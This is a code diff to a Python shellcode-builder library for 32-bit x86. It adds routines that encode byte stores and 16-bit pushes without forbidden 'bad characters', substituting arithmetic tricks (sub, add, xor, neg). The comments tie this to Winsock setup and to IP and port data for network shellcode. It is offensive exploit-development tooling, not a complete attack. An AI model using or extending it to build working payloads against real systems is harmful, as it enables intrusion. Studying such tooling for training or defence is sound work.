@@ -18,6 +18,25 @@ from shellcode.push_string import push_dword, push_string
 
 MASK = 0xFFFFFFFF
 
+# 32-bit registers whose ``[reg]`` operand encodes with mod=00 and no SIB byte
+# or displacement.  ``esp``/``ebp`` are intentionally omitted because they would
+# need extra encoding bytes, which makes byte-exact bad-char checks unreliable.
+_BASE_REGISTER_CODES = {
+    "eax": 0,
+    "ecx": 1,
+    "edx": 2,
+    "ebx": 3,
+    "esi": 6,
+    "edi": 7,
+}
+
+# Low-byte register names for the registers that can be used as a scratch
+# value register (esi/edi have no low-byte form in 32-bit mode).
+_LOW_BYTE_REGISTERS = {"eax": "al", "ecx": "cl", "edx": "dl", "ebx": "bl"}
+
+# Low-word register names for the compact ``mov reg16, imm16`` encoding.
+_LOW_WORD_REGISTERS = {"eax": "ax", "ecx": "cx", "edx": "dx", "ebx": "bx"}
+
 class RotateDirection(Enum):
     RIGHT = auto()
     LEFT = auto()
@@ -143,6 +162,32 @@ class ShellcodeHelper:
         "mov ebx, eax;", # Move the base address to EBX for find_function
       ]
       return asm
+
+    def push_word(self, value: int, clean_reg: str = "eax"):
+      """Push a zero-extended 16-bit *value* onto the stack.
+
+      Keeps the compact, null-free ``xor reg, reg; mov reg16, value; push reg``
+      form when every encoded byte is clean, and otherwise falls back to the
+      bad-byte-free dword construction used for hashes.  Used for the Winsock
+      version word (``0x0202``) and similar small constants.
+      """
+      value &= 0xFFFF
+      register_code = _BASE_REGISTER_CODES.get(clean_reg)
+      low_word = _LOW_WORD_REGISTERS.get(clean_reg)
+      if register_code is not None and low_word is not None:
+        compact = (
+          bytes((0x31, 0xC0 | (register_code << 3) | register_code))
+          + bytes((0x66, 0xB8 + register_code, value & 0xFF, value >> 8))
+          + bytes((0x50 + register_code,))
+        )
+        if not any(byte in self.bad_bytes for byte in compact):
+          return [
+            f"xor {clean_reg}, {clean_reg};",
+            f"mov {low_word}, {hex(value)};",
+            f"push {clean_reg};",
+          ]
+
+      return push_dword(value, clean_reg, self.bad_bytes)
 
     def _rotate_str(self, byte):
       """Rotate a 32-bit value right or left, matching the hash routine used in shellcode."""
@@ -306,8 +351,119 @@ class ShellcodeHelper:
       return asm
 
 
+    @staticmethod
+    def _modrm(op_extension: int, register_code: int) -> int:
+        """Return the ModRM byte for ``[reg]`` (mod=00) with *op_extension*."""
+        return ((op_extension & 0x07) << 3) | (register_code & 0x07)
+
+    def _plan_byte_write(self, byte_value: int, register: str) -> list[str]:
+        """Return assembly that stores *byte_value* at ``[register]``.
+
+        The stack-backed buffers this helper writes into are zeroed first (see
+        :meth:`get_clear_variables`), so a forbidden byte can be materialized
+        with arithmetic on the zeroed memory instead of being emitted as a
+        literal immediate.  Every 32-bit encoding considered here is checked
+        byte-for-byte against the configured bad-byte set, so the returned
+        instructions never contain a forbidden byte whenever a clean encoding
+        exists.  When none exists the literal form is returned so the caller's
+        bad-character analysis can point at the offending byte.
+        """
+        register_code = _BASE_REGISTER_CODES.get(register)
+        bad = set(self.bad_bytes)
+
+        def is_clean(encoded: bytes) -> bool:
+            return not any(byte in bad for byte in encoded)
+
+        # The addressing mode for esp/ebp needs extra encoding bytes we do not
+        # model, so keep the plain literal form for those registers.
+        if register_code is None:
+            return [f"mov byte ptr[{register}], {hex(byte_value)};"]
+
+        def arithmetic(op_extension: int, mnemonic: str, immediate: int):
+            encoded = bytes(
+                (0x80, self._modrm(op_extension, register_code), immediate)
+            )
+            if is_clean(encoded):
+                return f"{mnemonic} byte ptr[{register}], {hex(immediate)};"
+            return None
+
+        # Preferred: a plain move, when neither the immediate nor the opcode
+        # bytes are forbidden.
+        direct = bytes((0xC6, self._modrm(0, register_code), byte_value & 0xFF))
+        if is_clean(direct):
+            return [f"mov byte ptr[{register}], {hex(byte_value)};"]
+
+        # Single subtraction: [reg] is zero, so 0 - immediate == byte_value.
+        single = arithmetic(5, "sub", (-byte_value) & 0xFF)
+        if single is not None:
+            return [single]
+
+        # Combine two clean additions/subtractions so their net effect is
+        # byte_value.
+        clean_immediates = [value for value in range(256) if value not in bad]
+        for first_extension, first_mnemonic in ((0, "add"), (5, "sub")):
+            first_line = None
+            for first in clean_immediates:
+                first_line = arithmetic(first_extension, first_mnemonic, first)
+                if first_line is None:
+                    break  # opcode byte is forbidden: no arithmetic encoding
+                running = first if first_extension == 0 else (-first) & 0xFF
+                for second_extension, second_mnemonic in ((0, "add"), (5, "sub")):
+                    if second_extension == 0:
+                        second = (byte_value - running) & 0xFF
+                    else:
+                        second = (running - byte_value) & 0xFF
+                    if second in bad:
+                        continue
+                    second_line = arithmetic(
+                        second_extension, second_mnemonic, second
+                    )
+                    if second_line is not None:
+                        return [first_line, second_line]
+            if first_line is None:
+                break
+
+        # XOR pair: ``0 ^ a ^ b == byte_value``.  This uses a different ModRM
+        # byte than add/sub, covering bad-byte sets that forbid those forms
+        # (for example '/' == 0x2f, a common URL byte).
+        for first in clean_immediates:
+            second = first ^ (byte_value & 0xFF)
+            if second in bad:
+                continue
+            first_line = arithmetic(6, "xor", first)
+            second_line = arithmetic(6, "xor", second)
+            if first_line is not None and second_line is not None:
+                return [first_line, second_line]
+
+        # Last resort: build the value in a scratch register and store its low
+        # byte, avoiding the 0x80 arithmetic opcode entirely.
+        scratch = next(
+            candidate
+            for candidate in ("eax", "ecx", "edx", "ebx")
+            if candidate != register
+        )
+        scratch_code = _BASE_REGISTER_CODES[scratch]
+        negated = (-byte_value) & MASK
+        load = bytes((0xB8 + scratch_code,)) + negated.to_bytes(4, "little")
+        negate = bytes((0xF7, 0x18 | scratch_code))
+        store = bytes((0x88, (scratch_code << 3) | register_code))
+        if is_clean(load) and is_clean(negate) and is_clean(store):
+            return [
+                f"mov {scratch}, 0x{negated:08x};",
+                f"neg {scratch};",
+                f"mov byte ptr[{register}], {_LOW_BYTE_REGISTERS[scratch]};",
+            ]
+
+        return [f"mov byte ptr[{register}], {hex(byte_value)};"]
+
     def set_variable_data(self, name: str, data, reg_addr: str = "edi") -> list[str]:
-      """Emit byte writes that copy raw data into a reserved stack buffer."""
+      """Emit byte writes that copy raw data into a reserved stack buffer.
+
+      Each byte is written with a bad-character-aware store: when a literal
+      immediate would contain a forbidden byte (common for IP addresses and
+      ports copied into ``sockaddr_in``), an arithmetic alternative is emitted
+      instead so the generated shellcode stays clean.
+      """
       register = self._validate_register(reg_addr)
       self._offset(name)
 
@@ -326,7 +482,7 @@ class ShellcodeHelper:
 
       for index, byte_value in enumerate(data_bytes):
         if byte_value != 0x00:
-            instructions.append(f"mov byte ptr[{register}], {hex(byte_value)};")
+            instructions.extend(self._plan_byte_write(byte_value, register))
         if index != len(data_bytes) - 1:
             instructions.append(f"inc {register};")
 
